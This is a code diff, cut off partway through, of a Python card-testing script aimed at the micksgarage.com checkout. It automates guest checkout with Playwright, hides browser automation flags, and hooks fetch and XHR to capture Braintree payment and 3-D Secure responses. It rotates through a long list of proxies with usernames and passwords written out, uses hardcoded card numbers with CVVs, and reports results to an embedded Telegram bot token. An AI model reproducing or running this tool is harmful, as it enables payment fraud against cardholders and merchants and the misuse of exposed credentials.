@@ -1,307 +1,139 @@
 #!/usr/bin/env python3
 # ============================================================
-#  proxy_test.py — v2 — test proxies, send working to Telegram
+#  micks_test.py — v40 — v39 + proxy rotation (45 working)
 # ============================================================
 
-import asyncio
-import time
+import os
 import json
-import re
+import time
+import asyncio
 import httpx
 from playwright.async_api import async_playwright
 
-TEST_URL = "https://www.micksgarage.com/basket/jfkwlhc79wazxwyuhxrp3"
-TIMEOUT_MS = 30000
+MICKS_URL = "https://www.micksgarage.com"
+BASKET_URL = "https://www.micksgarage.com/basket/jfkwlhc79wazxwyuhxrp3"
+
 TG_BOT_TOKEN = "7327856614:AAG9fY6rjp_wPKTLNnQCgoZdzagla3h9-80"
 TG_CHAT_ID = "6843321125"
 
-RAW = """
-34.43.46.91:80:kdkayekb:4jfl88kr05ci
-34.43.46.91:443:kdkayekb:4jfl88kr05ci
-34.43.46.91:443
-us-nj.stealthtunnel.net:6060:o0i6f039le1bozi:62B358D4-5ED7-E14C-A931-1D1381A738E6
-se-sto.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-se-kis.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-se-sto.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-se-got.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-se-got.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-es-mad.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-ca.stealthtunnel.net:6060:o0i6f039le1bozi:62B358D4-5ED7-E14C-A931-1D1381A738E6
-ca-mon.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-us-los.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-jp-tok.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-uk-lon.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-us-nyc.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-de-ber.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-ca-tor.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-ca-tor.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-us-atl.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-in-ban.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-in-ban.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-ca-mon.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-ch-zur.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-es-mad.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-134.209.29.120:3128
-23.188.208.26:58049:MamunBoss:Update_Verizon
-193.187.88.220:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-155.223.64.100:8080:ebru.devlen:ed.26.ad.
-198.199.86.11:3128
-51.146.138.10:61234:user_0c04fc78dc44:ROc1Y3Ux
-23.188.208.26:58008:MamunBoss:Update_Verizon
-45.130.87.3:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-194.33.9.114:64170:nWtrJqsb:RYYEE72Y
-45.145.162.63:58536:nWtrJqsb:RYYEE72Y
-193.187.88.216:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-194.33.9.136:49520:nWtrJqsb:RYYEE72Y
-9.236.133.5:22663:valorbotP818i:iTR3ZMI5Efw6
-135.148.117.75:59813:oldg6k2r:oLdG6k2R
-46.29.2.168:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-91.240.66.5:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-155.223.64.100:8080:05220000619:47068590166
-89.187.170.130:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-200.203.2.192:5432:j9gg8:qjgc1fj4
-200.203.3.183:5432:j9gg8:qjgc1fj4
-161.35.70.249:80
-5.249.177.8:5433:9T1GYK9U3S2B:SAWF8Y0JHSB0
-178.92.113.185:5432:nd3xp:rtuwa5ml
-178.92.113.59:5432:nd3xp:rtuwa5ml
-178.92.112.155:5432:nd3xp:rtuwa5ml
-181.177.72.51:8800:213287:jP3gx6hBPhN
-181.177.72.27:8800:213287:jP3gx6hBPhN
-51.146.137.77:61234:user_cb5c8d152e1c:JLKDFHbf
-178.92.113.105:5432:nd3xp:rtuwa5ml
-193.187.88.218:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-193.254.17.97:64708:1DnugnypC:4yPtzMd3f
-69.33.37.119:62262:tbsjcyzy:DLsg1wxvzwf6
-69.33.57.228:51669:ojzuhzfd:UA2peViKA2Oh
-200.203.3.30:5432:j9gg8:qjgc1fj4
-200.203.1.44:5432:j9gg8:qjgc1fj4
-200.203.7.161:5432:j9gg8:qjgc1fj4
-200.203.5.139:5432:j9gg8:qjgc1fj4
-200.203.5.151:5432:j9gg8:qjgc1fj4
-200.203.4.3:5432:j9gg8:qjgc1fj4
-200.203.1.11:5432:j9gg8:qjgc1fj4
-143.110.179.109:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-198.29.112.46:58369:gwtvzumh:HnJX2CbnTmci
-198.29.112.81:53515:dvjcqeka:iP1oVs83z5Zz
-200.203.2.95:5432:j9gg8:qjgc1fj4
-198.29.112.79:52983:rzimkkmw:2gjCe2j7WBHM
-198.29.112.143:58511:ccynhgjb:T3Wiku2QnjLW
-198.29.112.139:50883:ecfntjko:eFUuHrkS6HG3
-198.29.112.138:63222:fecyblcz:wepP1oVktfiH
-193.187.88.222:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-91.240.66.6:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-178.92.112.177:5432:nd3xp:rtuwa5ml
-45.130.87.16:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-200.203.6.211:5432:j9gg8:qjgc1fj4
-198.29.112.144:60016:sqhxrgsx:4a0JyWZ7ySMY
-200.203.6.32:5432:j9gg8:qjgc1fj4
-198.29.112.119:57220:rshqgbdm:qaZgHRTd98Il
-175.29.133.8:5433:799JRELTBPAE:F7BQ7D3EQSQA
-198.29.112.141:65304:hltscjwr:kMMFSFBntLh8
-198.29.112.41:60043:fkortznj:2qHT4FbebxVo
-200.203.3.172:5432:j9gg8:qjgc1fj4
-91.240.67.17:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-89.187.185.78:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-200.203.7.30:5432:j9gg8:qjgc1fj4
-198.29.112.82:54656:wnidutnq:FJt81l8jEpCa
-198.29.112.54:57741:bhzqiaom:9Qihk1U8ORmn
-198.29.107.180:55057:lpckarql:gVZdifmMaQjN
-198.29.112.140:62177:lghkbhrn:i3vb4nMESlFr
-198.29.112.142:57918:wqdxvhcc:DoYNnJh7MJL3
-200.203.1.132:5432:j9gg8:qjgc1fj4
-143.110.177.84:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-84.17.63.67:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-198.29.107.190:57724:krkjfkjd:km6K8lbiu3tV
-198.29.107.186:56435:euaofhbj:36XOiOjFe8FH
-185.152.67.132:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-198.29.107.141:53165:ojqkwiug:pzvnmoWJ8HDE
-198.29.107.142:56151:lxihaubi:MWgQqvd6k3FB
-202.41.171.9:2086:1101400099291:mooyor4556
-202.41.171.9:2086:3700900107896:ratchaburi79
-202.41.171.9:2086:1909900310292:idAidA0505
-103.170.254.12:49447:fxqi6j3t:fXqI6j3T
-181.177.75.209:8800:213287:jP3gx6hBPhN
-202.41.171.9:2086:3102002486968:gaogaigar
-139.162.78.109:8080
-155.223.64.100:8080:esra.karatas:Esra2201
-45.130.86.12:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-200.203.2.140:5432:j9gg8:qjgc1fj4
-200.203.3.110:5432:j9gg8:qjgc1fj4
-200.203.2.201:5432:j9gg8:qjgc1fj4
-200.203.6.203:5432:j9gg8:qjgc1fj4
-200.203.4.68:5432:j9gg8:qjgc1fj4
-82.117.94.14:63126:RrkJjUqfT:jYEH6Emdg
-198.29.107.149:51041:eyzbuntg:Z2moaitc7ydC
-198.29.107.187:57982:qwahzvve:1xE0aBkKC9Cl
-198.29.107.201:56085:shrvscob:JdBSD3mgNIJR
-198.29.107.218:58793:yakpoozu:s6Z4wjMRXCZ3
-198.29.107.148:53473:cuyjfioa:24w7WM7vaY6e
-103.204.108.142:12345:naveed:Qwerty_123ABC
-103.183.121.59:34219:y7g4dd8d:Buw96jtGFKA5
-198.29.107.195:63035:xogzddfh:6AIlbiwbUBKy
-139.59.1.14:8080
-198.29.107.145:54050:nqeiwuza:V3wOo9Tk5NH6
-185.192.124.108:4443:user:passwrd
-198.29.107.175:54133:iqtpbytq:b9jkYzLloM2h
-128.199.202.122:8080
-198.29.107.183:61829:qplryvju:BTo2H1bPI7Pd
-198.29.107.222:49631:nqbxbbuy:wYgis4dyVC2W
-181.177.72.155:8800:213287:jP3gx6hBPhN
-181.177.75.131:8800:213287:jP3gx6hBPhN
-181.177.75.83:8800:213287:jP3gx6hBPhN
-138.199.2.53:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-45.130.87.18:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-91.240.67.15:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-102.244.78.61:8086
-102.244.78.61:8089
-102.244.78.61:8090
-195.181.163.139:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-82.102.30.131:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-92.223.73.37:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-196.244.48.124:12345:naveed:Qwerty_123ABC
-196.244.48.126:12345:naveed:Qwerty_123ABC
-69.33.57.208:53384:hguslkep:VdkJUZpgo6Dr
-102.129.151.204:1103:user205740:8f39bh
-198.29.112.125:51474:pcxdfjyq:TW9dKzOHKEOG
-198.29.112.120:65410:cftckinz:FRx3nO8BqMhT
-9.236.133.23:45765:valorbotP818i:iTR3ZMI5Efw6
-179.61.252.128:21300:bryanmopo45082:LybCY3F32
-3.133.104.151:443:sinamtg:11223344
-188.221.9.22:1337:0RHWDqLlr3ju:ip5OzdDP3qBX
-51.241.126.32:1337:r6Xb9yQecDJF:nWLDOpuvwC30
-102.244.78.61:8083
-102.244.78.61:8081
-102.244.78.61:8080
-102.244.78.61:8088
-102.244.78.61:8087
-102.244.78.61:8084
-102.244.78.61:8084:kdkayekb:4jfl88kr05ci
-102.244.78.61:8082
-181.177.72.113:8800:213287:jP3gx6hBPhN
-181.177.72.65:8800:213287:jP3gx6hBPhN
-181.177.75.228:8800:213287:jP3gx6hBPhN
-181.177.75.29:8800:213287:jP3gx6hBPhN
-91.240.65.6:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-185.232.23.118:10780:purevpn0s14800934:nyT8%21g.cUly6
-4.144.146.21:80
-ca1.cactussstp.com:3129:bvmbsmie:shibby2511
-uk-free-proxy.g-w.info:59782:meetthejack:8ohlsid7hlPenEdsAbQ
-de-free-proxy.g-w.info:59784:smoothysuck:ublIUnbiybkvDfgg
-ca1.cactussstp.com:3129:hughmuir2:lisamarie11
-ca1.cactussstp.com:81:uncpjndo:w77Ebc0h2A
-ca1.cactussstp.com:3129:uncpjndo:w77Ebc0h2A
-pg.stealthtunnel.net:6060:o0i6f039le1bozi:62B358D4-5ED7-E14C-A931-1D1381A738E6
-is-rey.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-us3.cactussstp.com:8080:hughmuir2:lisamarie11
-us3.cactussstp.com:81:hughmuir2:lisamarie11
-ca1.cactussstp.com:8080:uncpjndo:w77Ebc0h2A
-ca1.cactussstp.com:81:bvmbsmie:shibby2511
-ca-free-proxy.g-w.info:59785:diehard33:3liubjnixc8456789i
-us3.cactussstp.com:81:bvmbsmie:shibby2511
-au1.cactussstp.com:8080:uncpjndo:w77Ebc0h2A
-us3.cactussstp.com:8080:bvmbsmie:shibby2511
-us3.cactussstp.com:3129:uncpjndo:w77Ebc0h2A
-us3.cactussstp.com:3129:bvmbsmie:shibby2511
-102.244.78.61:8085
-au1.cactussstp.com:8080:hughmuir2:lisamarie11
-au1.cactussstp.com:3129:bvmbsmie:shibby2511
-au1.cactussstp.com:3129:hughmuir2:lisamarie11
-pl1.cactussstp.com:81:uxhyvisz:3LF6iyxs19
-us3.cactussstp.com:81:uncpjndo:w77Ebc0h2A
-us3.cactussstp.com:8080:uncpjndo:w77Ebc0h2A
-ch1.cactussstp.com:3129:bvmbsmie:shibby2511
-ch1.cactussstp.com:3129:uncpjndo:w77Ebc0h2A
-ch1.cactussstp.com:3129:hughmuir2:lisamarie11
-ca1.cactussstp.com:81:uxhyvisz:3LF6iyxs19
-ca1.cactussstp.com:8080:bvmbsmie:shibby2511
-ca1.cactussstp.com:81:hughmuir2:lisamarie11
-gateway-002.ro-proxy.com:10009:PXkTVXQW:qvCBNZG8
-gateway-001.ro-proxy.com:10009:b2i2YX54:KY3qWoce
-ca2.cactussstp.com:81:uxhyvisz:3LF6iyxs19
-dbproxy.fszek.hu:3128:0210011612042:0523
-ch1.cactussstp.com:3129:yefprelf:dr2gsmab
-md1.cactussstp.com:81:uxhyvisz:3LF6iyxs19
-ca1.cactussstp.com:8080:hughmuir2:lisamarie11
-us3.cactussstp.com:3129:hughmuir2:lisamarie11
-au1.cactussstp.com:3129:uncpjndo:w77Ebc0h2A
-is-rey.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-us3.cactussstp.com:81:uxhyvisz:3LF6iyxs19
-au1.cactussstp.com:81:hughmuir2:lisamarie11
-au1.cactussstp.com:81:uncpjndo:w77Ebc0h2A
-ch-zur.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-us-buf.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-native.cometvpn.com:12323:01M4RJRZZRCP6WSVE53J8Y9VBA:8uYcfn0dOorwrrCw_session-Xivqotwo_lifetime-24h_skipispstatic-1
-s3.airproxy.io:40502:alphalead:xym7SLXRhS3LBG
-185.232.23.114:10780:purevpn0s14800934:nyT8%21g.cUly6
-uk3.cactussstp.com:3129:bvmbsmie:shibby2511
-uk2.cactussstp.com:81:bvmbsmie:shibby2511
-uk3.cactussstp.com:3129:uncpjndo:w77Ebc0h2A
-uk3.cactussstp.com:3129:hughmuir2:lisamarie11
-uk3.cactussstp.com:81:uxhyvisz:3LF6iyxs19
-uk2.cactussstp.com:3129:uncpjndo:w77Ebc0h2A
-uk2.cactussstp.com:8080:hughmuir2:lisamarie11
-uk3.cactussstp.com:81:bvmbsmie:shibby2511
-uk2.cactussstp.com:3129:hughmuir2:lisamarie11
-uk2.cactussstp.com:81:uxhyvisz:3LF6iyxs19
-uk2.cactussstp.com:3129:bvmbsmie:shibby2511
-uk3.cactussstp.com:8080:uncpjndo:w77Ebc0h2A
-uk3.cactussstp.com:81:uncpjndo:w77Ebc0h2A
-uk3.cactussstp.com:8080:bvmbsmie:shibby2511
-uk2.cactussstp.com:81:hughmuir2:lisamarie11
-uk3.cactussstp.com:81:hughmuir2:lisamarie11
-nl1.cactussstp.com:81:uxhyvisz:3LF6iyxs19
-bul2.stealthtunnel.net:6060:o0i6f039le1bozi:62B358D4-5ED7-E14C-A931-1D1381A738E6
-uk2.cactussstp.com:81:uncpjndo:w77Ebc0h2A
-uk2.cactussstp.com:8080:uncpjndo:w77Ebc0h2A
-uk3.cactussstp.com:8080:hughmuir2:lisamarie11
-uk2.cactussstp.com:8080:bvmbsmie:shibby2511
-uk4.cactussstp.com:81:uxhyvisz:3LF6iyxs19
-uk1.cactussstp.com:81:uxhyvisz:3LF6iyxs19
-us9.cactussstp.com:8080:bvmbsmie:shibby2511
-us9.cactussstp.com:8080:hughmuir2:lisamarie11
-us-free-proxy.g-w.info:59781:user3proxyserver:huccuAn_oc7o87hubhjYY
-us-mia.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-us-mia.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-us-den.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-us-pho.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-us-las.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-us-den.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-lv1.cactussstp.com:81:uncpjndo:w77Ebc0h2A
-de-ber.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-us2.cactussstp.com:3129:uncpjndo:w77Ebc0h2A
-sk-bra.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-us2.cactussstp.com:81:bvmbsmie:shibby2511
-us-chi.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-us2.cactussstp.com:3129:bvmbsmie:shibby2511
-us2.cactussstp.com:81:uncpjndo:w77Ebc0h2A
-ro-buk.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-lv1.cactussstp.com:81:bvmbsmie:shibby2511
-us2.cactussstp.com:8080:uncpjndo:w77Ebc0h2A
-us2.cactussstp.com:8080:bvmbsmie:shibby2511
-us2.cactussstp.com:8080:hughmuir2:lisamarie11
-us9.cactussstp.com:8080:uncpjndo:w77Ebc0h2A
-sp1.stealthtunnel.net:6060:o0i6f039le1bozi:62B358D4-5ED7-E14C-A931-1D1381A738E6
-us-buf.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-kr-seo.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-us-chi.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-us-atl.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-pt1.cactussstp.com:3129:yefprelf:dr2gsmab
-154.9.131.106:45378:matwilland:T68DKKgz7c
-it-mil.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-us-nyc.pvdata.host:8080:g2rTXpNfPdcw2fzGtWKp62yH:nizar1elad2
-se-kis.pvdata.host:8080:xdTAwxgHVvgQATDpCQExmfYY:Nirvana12
-"""
+TEST_CARDS = [
+    "4147202599402987|04|2028|884",
+    "5287404427836421|10|2028|756",
+    "4801610653824671|02|2029|595",
+]
+
+# working proxies from proxy test, sorted by speed
+WORKING_PROXIES = [
+    "uk-free-proxy.g-w.info:59782:meetthejack:8ohlsid7hlPenEdsAbQ",
+    "bul2.stealthtunnel.net:6060:o0i6f039le1bozi:62B358D4-5ED7-E14C-A931-1D1381A738E6",
+    "sp1.stealthtunnel.net:6060:o0i6f039le1bozi:62B358D4-5ED7-E14C-A931-1D1381A738E6",
+    "181.177.75.209:8800:213287:jP3gx6hBPhN",
+    "181.177.72.155:8800:213287:jP3gx6hBPhN",
+    "181.177.75.83:8800:213287:jP3gx6hBPhN",
+    "181.177.75.131:8800:213287:jP3gx6hBPhN",
+    "de-free-proxy.g-w.info:59784:smoothysuck:ublIUnbiybkvDfgg",
+    "9.236.133.23:45765:valorbotP818i:iTR3ZMI5Efw6",
+    "181.177.72.113:8800:213287:jP3gx6hBPhN",
+    "pg.stealthtunnel.net:6060:o0i6f039le1bozi:62B358D4-5ED7-E14C-A931-1D1381A738E6",
+    "ca-free-proxy.g-w.info:59785:diehard33:3liubjnixc8456789i",
+    "s3.airproxy.io:40502:alphalead:xym7SLXRhS3LBG",
+    "us-free-proxy.g-w.info:59781:user3proxyserver:huccuAn_oc7o87hubhjYY",
+    "175.29.133.8:5433:799JRELTBPAE:F7BQ7D3EQSQA",
+    "179.61.252.128:21300:bryanmopo45082:LybCY3F32",
+    "154.9.131.106:45378:matwilland:T68DKKgz7c",
+    "102.129.151.204:1103:user205740:8f39bh",
+    "23.188.208.26:58049:MamunBoss:Update_Verizon",
+    "181.177.72.51:8800:213287:jP3gx6hBPhN",
+    "181.177.72.27:8800:213287:jP3gx6hBPhN",
+    "181.177.72.65:8800:213287:jP3gx6hBPhN",
+    "185.192.124.108:4443:user:passwrd",
+    "181.177.75.228:8800:213287:jP3gx6hBPhN",
+    "45.145.162.63:58536:nWtrJqsb:RYYEE72Y",
+    "103.204.108.142:12345:naveed:Qwerty_123ABC",
+    "102.244.78.61:8088",
+    "194.33.9.114:64170:nWtrJqsb:RYYEE72Y",
+    "102.244.78.61:8087",
+    "102.244.78.61:8090",
+    "102.244.78.61:8089",
+    "102.244.78.61:8081",
+    "102.244.78.61:8083",
+    "181.177.75.29:8800:213287:jP3gx6hBPhN",
+    "5.249.177.8:5433:9T1GYK9U3S2B:SAWF8Y0JHSB0",
+    "102.244.78.61:8086",
+    "23.188.208.26:58008:MamunBoss:Update_Verizon",
+    "102.244.78.61:8084",
+    "194.33.9.136:49520:nWtrJqsb:RYYEE72Y",
+    "102.244.78.61:8082",
+    "9.236.133.5:22663:valorbotP818i:iTR3ZMI5Efw6",
+    "135.148.117.75:59813:oldg6k2r:oLdG6k2R",
+    "102.244.78.61:8084:kdkayekb:4jfl88kr05ci",
+    "ca.stealthtunnel.net:6060:o0i6f039le1bozi:62B358D4-5ED7-E14C-A931-1D1381A738E6",
+    "us-nj.stealthtunnel.net:6060:o0i6f039le1bozi:62B358D4-5ED7-E14C-A931-1D1381A738E6",
+]
+
+CUSTOMER = {
+    "first_name": "Wafa",
+    "last_name": "Bro",
+    "email": "wafabro680@gmail.com",
+    "confirm_email": "wafabro680@gmail.com",
+    "phone": "2013887682",
+    "address1": "W45",
+    "address2": "W35",
+    "address3": "W45",
+    "town": "Carifnia",
+    "county": "W45",
+    "postcode": "W45 E56",
+}
+
+BLOCK_DOMAINS = [
+    "google-analytics.com", "googletagmanager.com", "doubleclick.net",
+    "facebook.net", "facebook.com", "tiktok.com", "klaviyo.com",
+    "clarity.ms", "bing.com", "bat.bing.com", "hotjar.com",
+    "cloudflareinsights.com", "wonderpush.com", "cookie-script.com",
+    "youtube.com", "ytimg.com", "googleadservices.com",
+]
+
+SUCCESS_PHRASES = [
+    "thank you for your order",
+    "thank you for your purchase",
+    "order received",
+    "order confirmed",
+    "order successful",
+    "payment successful",
+    "payment received",
+    "your order has been placed",
+    "we've received your order",
+    "we have received your order",
+]
+
+GUEST_SELECTORS = [
+    'button:has-text("Guest Checkout")',
+    'button:has-text("Guest checkout")',
+    'button:has-text("GUEST CHECKOUT")',
+    'button:has-text("Continue as Guest")',
+    'a:has-text("Guest Checkout")',
+    'a:has-text("Continue as Guest")',
+    'div[role="button"]:has-text("Guest")',
+]
+
+captured = {
+    "payment_method_token": None,
+    "nonce": None,
+    "lookup_response": None,
+    "charge_response": None,
+    "redirect_url": None,
+    "braintree_responses": [],
+}
 
 
 def log(msg):
-    print(f"[PROXY] {msg}", flush=True)
+    print(f"[MICKS] {msg}", flush=True)
 
 
-async def tg(text):
+async def tg_send_text(text):
     try:
-        async with httpx.AsyncClient(timeout=30) as c:
-            await c.post(
+        async with httpx.AsyncClient(timeout=30) as client:
+            await client.post(
                 f"https://api.telegram.org/bot{TG_BOT_TOKEN}/sendMessage",
                 data={"chat_id": TG_CHAT_ID, "text": text[:4000]},
             )
@@ -309,38 +141,18 @@ async def tg(text):
         pass
 
 
-def parse_proxies(raw):
-    out = []
-    seen = set()
-    for line in raw.strip().splitlines():
-        line = line.strip()
-        if not line:
-            continue
-        host = port = user = pw = None
-        m = re.match(r"^https?://([^:@]+):([^@]+)@([^:]+):(\d+)$", line)
-        if m:
-            user, pw, host, port = m.groups()
-        else:
-            m = re.match(r"^([^:@]+):([^@]+)@([^:]+):(\d+)$", line)
-            if m:
-                user, pw, host, port = m.groups()
-            else:
-                parts = line.split(":")
-                if len(parts) == 4:
-                    host, port, user, pw = parts
-                elif len(parts) == 2:
-                    host, port = parts
-                else:
-                    continue
-        key = f"{host}:{port}:{user}:{pw}"
-        if key in seen:
-            continue
-        seen.add(key)
-        out.append({"host": host, "port": port, "user": user, "pw": pw})
-    return out
+def parse_proxy_str(s):
+    parts = s.split(":")
+    if len(parts) == 4:
+        host, port, user, pw = parts
+        return {"host": host, "port": port, "user": user, "pw": pw}
+    elif len(parts) == 2:
+        host, port = parts
+        return {"host": host, "port": port, "user": None, "pw": None}
+    return None
 
 
-def to_playwright_proxy(p):
+def to_pw_proxy(p):
     return {"server": f"http://{p['host']}:{p['port']}", "username": p.get("user"), "password": p.get("pw")}
 
 
@@ -350,38 +162,639 @@ def fmt_proxy(p):
     return f"{p['host']}:{p['port']}"
 
 
-async def test_one(browser, proxy):
-    t0 = time.time()
+INIT_SCRIPT = """
+Object.defineProperty(navigator, 'webdriver', {get: () => undefined});
+Object.defineProperty(navigator, 'languages', {get: () => ['en-GB', 'en']});
+Object.defineProperty(navigator, 'platform', {get: () => 'Win32'});
+
+window.__micksCaptured = {
+    requests: [],
+    charge_response: null,
+    lookup_response: null,
+    nonce: null,
+    payment_method_token: null,
+    braintree_responses: [],
+};
+
+const _record = (type, method, url, body, status, response) => {
+    try {
+        window.__micksCaptured.requests.push({
+            ts: Date.now(), type, method, url: url.substring(0, 300),
+            body: body ? String(body).substring(0, 3000) : null,
+            status, response: response ? String(response).substring(0, 3000) : null,
+        });
+        if (url.includes('braintree') || url.includes('guestbraintreepostpayment')) {
+            window.__micksCaptured.braintree_responses.push({
+                ts: Date.now(), url: url.substring(0, 300),
+                status, response: response ? String(response).substring(0, 3000) : null,
+            });
+        }
+        if (url.includes('/three_d_secure/lookup') && response) {
+            window.__micksCaptured.lookup_response = response;
+            try {
+                const j = JSON.parse(response);
+                if (j.paymentMethod) window.__micksCaptured.nonce = j.paymentMethod.nonce;
+            } catch(e){}
+        }
+        if (url.includes('guestbraintreepostpayment') && response) {
+            window.__micksCaptured.charge_response = response;
+            try {
+                const j = JSON.parse(response);
+                window.__micksCaptured.payment_method_token = j.PaymentMethodToken;
+            } catch(e){}
+        }
+    } catch(e) {}
+};
+
+const _origFetch = window.fetch;
+window.fetch = function(...args) {
+    const url = typeof args[0] === 'string' ? args[0] : (args[0] && args[0].url) || '';
+    const method = (args[1] && args[1].method) || 'GET';
+    const body = (args[1] && args[1].body) || null;
+    return _origFetch.apply(this, args).then(async res => {
+        let text = '';
+        const ct = res.headers.get('content-type') || '';
+        if (ct.includes('json') || ct.includes('text')) {
+            try { const clone = res.clone(); text = await clone.text(); } catch(e){}
+        }
+        _record('FETCH', method, url, body, res.status, text);
+        return res;
+    });
+};
+
+const _origXHR = window.XMLHttpRequest;
+function _XHR() {
+    const xhr = new _origXHR();
+    const open = xhr.open;
+    const send = xhr.send;
+    xhr.open = function(method, url) {
+        xhr.__url = url;
+        xhr.__method = method;
+        return open.apply(xhr, arguments);
+    };
+    xhr.send = function(body) {
+        xhr.addEventListener('load', function() {
+            try {
+                _record('XHR', xhr.__method || 'GET', xhr.__url || '', body || null, xhr.status, xhr.responseText);
+            } catch(e){}
+        });
+        return send.apply(xhr, arguments);
+    };
+    return xhr;
+}
+window.XMLHttpRequest = _XHR;
+"""
+
+
+def find_charge_in_page_data(page_data):
+    if not page_data:
+        return None
+    reqs = page_data.get("requests") or []
+    for r in reversed(reqs):
+        url = (r.get("url") or "").lower()
+        if "guestbraintreepostpayment" in url and r.get("response"):
+            try:
+                return json.loads(r["response"])
+            except Exception:
+                pass
+    cr_raw = page_data.get("charge_response")
+    if cr_raw:
+        try:
+            return json.loads(cr_raw) if isinstance(cr_raw, str) else cr_raw
+        except Exception:
+            pass
+    return None
+
+
+def detect_3ds_anywhere(page_data):
+    if not page_data:
+        return False
+    reqs = page_data.get("requests") or []
+    for r in reqs:
+        url = (r.get("url") or "").lower()
+        if ("cardinalcommerce" in url or "centinelapi" in url
+                or "/three_d_secure" in url
+                or ("3ds" in url and "lookup" not in url)):
+            return True
+    return False
+
+
+def detect_success_in_text(text):
+    if not text:
+        return None
+    t = text.lower()
+    for ph in SUCCESS_PHRASES:
+        if ph in t:
+            return ph
+    return None
+
+
+def extract_result(charge: dict, page_data: dict = None) -> tuple:
+    status = error_code = error_msg = None
+    source = "none"
+
+    if isinstance(charge, dict) and charge:
+        status = charge.get("Status")
+        err = charge.get("ErrorDetails") or {}
+        error_code = err.get("ErrorCode")
+        error_msg = err.get("ErrorMessage")
+        source = "charge"
+
+        if not error_msg:
+            pr = charge.get("PaymentResponse") or {}
+            if pr.get("ProviderStatus"):
+                error_msg = pr.get("ProviderStatus")
+                source = "charge.PaymentResponse"
+
+        if not error_msg:
+            tds = charge.get("ThreeDSecureResponse")
+            if tds:
+                if isinstance(tds, dict):
+                    error_msg = tds.get("ErrorMessage") or tds.get("StatusMessage") or str(tds)[:200]
+                else:
+                    error_msg = str(tds)[:200]
+                source = "charge.ThreeDSecureResponse"
+
+    return status, error_code, error_msg, source
+
+
+def classify_micks(status, error_code, error_msg):
+    if status == 1:
+        return "CHARGE — approved"
+
+    raw = (error_msg or "").strip()
+
+    desc = raw
